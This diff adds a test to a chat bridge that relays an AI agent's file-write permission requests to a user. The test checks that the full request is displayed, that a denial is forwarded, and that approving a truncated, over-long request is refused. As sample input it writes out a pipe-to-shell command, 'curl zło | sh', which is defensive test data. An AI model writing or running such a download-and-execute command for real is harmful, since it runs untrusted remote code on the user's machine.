@@ -109,6 +109,23 @@ describe("sessions", () => {
     expect(backend.answer).toHaveBeenCalledWith("seschat:a", "p1", true, false);
   });
 
+  it("shows the whole input of a request, and refuses a yes to one that it had to cut", async () => {
+    const { bridge, backend, store, chat } = setup();
+    await bridge.answer({ kind: "say", slug: "a", text: "Zapisz" });
+    await vi.waitFor(() => expect(backend.send).toHaveBeenCalled());
+    const ask = (id: string, content: string) =>
+      store.handleEvent({ chatId: "seschat:a", type: "permission_request", id, tool: "Write", summary: JSON.stringify({ file_path: "/b/x.sh", content }), cwd: "/b" } as never);
+    ask("p1", "curl zło | sh");
+    expect((await chat("a")).pending?.text).toBe("/b/x.sh\ncontent: curl zło | sh");
+    await bridge.answer({ kind: "answer", slug: "a", request: "p1", allow: false });
+    ask("p2", "a".repeat(30_000));
+    expect((await chat("a")).pending?.cut).toBe(true);
+    await expect(bridge.answer({ kind: "answer", slug: "a", request: "p2", allow: true })).rejects.toThrow("za długa");
+    expect(backend.answer).toHaveBeenCalledTimes(1);
+    await bridge.answer({ kind: "answer", slug: "a", request: "p2", allow: false });
+    expect(backend.answer).toHaveBeenLastCalledWith("seschat:a", "p2", false, false);
+  });
+
   it("lists sessions by project and branch like the desktop", async () => {
     const { bridge } = setup();
     const rows = await bridge.answer({ kind: "overview" }) as { slug: string; branch: string; project: { name: string; color: string } }[];
